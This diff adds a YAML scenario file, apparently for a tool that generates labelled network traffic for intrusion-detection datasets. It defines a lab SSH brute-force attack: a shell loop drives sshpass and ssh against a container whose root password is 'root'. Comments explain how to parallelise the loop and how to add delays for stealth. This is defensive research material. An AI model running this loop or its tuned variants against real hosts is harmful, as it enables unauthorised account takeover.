@@ -1,0 +1,75 @@
+type: single-target
+# "Naive scripted attacker" SSH brute-force: a plain POSIX shell loop driving the GENUINE OpenSSH
+# client, one real `ssh` connection per password guess, strictly sequential. Unlike hydra/medusa/
+# ncrack/patator (each of which uses its own SSH library and its own parallel engine), this is the
+# actual `ssh` binary that a benign user runs -- so its handshake, banner, and one-TCP-conn-per-
+# attempt pattern are the hardest for a flow-based NIDS to separate from legitimate logins. That
+# makes it a valuable boundary/baseline class. Built from `alpine` + `apk add sshpass openssh-client`
+# (sshpass feeds the password non-interactively; `pip`/compilation not involved). The tiny inline
+# wordlist ends with the target's real password ("root"); the loop `break`s on the first success and
+# exits 0 -> ConCap marks the scenario successful and runs flow extraction (no `partial-` artifacts).
+# ssh flags: -n keeps ssh from swallowing the loop's stdin (the wordlist), password-only auth is
+# forced so it can't fall back to pubkey, and host-key checking is disabled for the ephemeral target.
+attacker:
+  name: sshpass
+  image: alpine:latest
+  # Wordlist knobs (in the awk below): N = number of password guesses generated; K = which line
+  # holds the real password ("root"), so the tool cracks at attempt K. Set K > N to never crack.
+  atkCommand: >-
+    apk add --no-cache sshpass openssh-client &&
+    awk -v n=50 -v k=20 'BEGIN{for(i=1;i<=n;i++){if(i==k)print "root";else printf "pw%06d\n",i}}' > /tmp/wl.txt &&
+    while IFS= read -r pw; do
+    if sshpass -p "$pw" ssh -n
+    -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null
+    -o PreferredAuthentications=password -o PubkeyAuthentication=no
+    -o NumberOfPasswordPrompts=1 -o ConnectTimeout=5
+    -p 22 "root@$TARGET_IP" true 2>/dev/null;
+    then echo "SUCCESS password=$pw"; break;
+    else echo "FAIL password=$pw"; fi;
+    done < /tmp/wl.txt
+  # atkTime omitted on purpose: the loop self-terminates (break on success, or wordlist exhausted)
+  # and exits 0. With a LARGE wordlist add e.g. `atkTime: 300s` -- ConCap prepends `timeout <atkTime>`
+  # which binds only the FIRST command in the `&&` chain, but here the brute-force loop already runs
+  # inside ConCap's own `( ... )` wrapper as the last stage, so the timeout would fire on `apk`; to
+  # hard-cap the loop itself wrap the whole command in `sh -c "..."`.
+  #
+  # ---- TUNING KNOBS (documented; not applied here) ----
+  #   Concurrency / threads: sequential by design (that IS the naive-baseline fingerprint). To
+  #     parallelize, background each attempt (`sshpass ... &`) and cap in-flight jobs with a counter,
+  #     or drive it with xargs, e.g.
+  #     `xargs -P 4 -I{} sshpass -p {} ssh -n <opts> root@$TARGET_IP true < /tmp/wl.txt`.
+  #   Inter-attempt delay / timing (stealth): add `sleep <secs>` inside the loop between attempts;
+  #     `-o ConnectTimeout=<secs>` bounds each attempt (set to 5).
+  #   Connection reuse / persistence: none available -- the `ssh` client opens a new TCP connection
+  #     per invocation and cannot reuse one connection across DIFFERENT passwords, so every guess is
+  #     its own flow (7 fails + 1 success = 8 flows). This inability to reuse is exactly what makes it
+  #     the naive baseline; the specialized tools (patator persistent=1, ncrack at=N) can pack many
+  #     guesses onto one connection, this cannot.
+  cpuRequest: 300m
+  memRequest: 512Mi
+target:
+  name: sshd
+  image: rastasheep/ubuntu-sshd:18.04   # OpenSSH on port 22; root password is "root"
+  cpuRequest: 200m
+  memRequest: 256Mi
+  startupProbe:
+    tcpSocket:
+      port: 22
+    initialDelaySeconds: 3
+    periodSeconds: 3
+    failureThreshold: 20
+network:
+  bandwidth: 100mbit
+  queueSize: 100ms
+  limit: 10000
+  delay: 0ms
+  jitter: 0ms
+  distribution: normal
+  loss: 0%
+  corrupt: 0%
+  duplicate: 0%
+  seed: "0"
+labels:
+  label: 1
+  category: "brute-force"
+  subcategory: "ssh-sshpass"
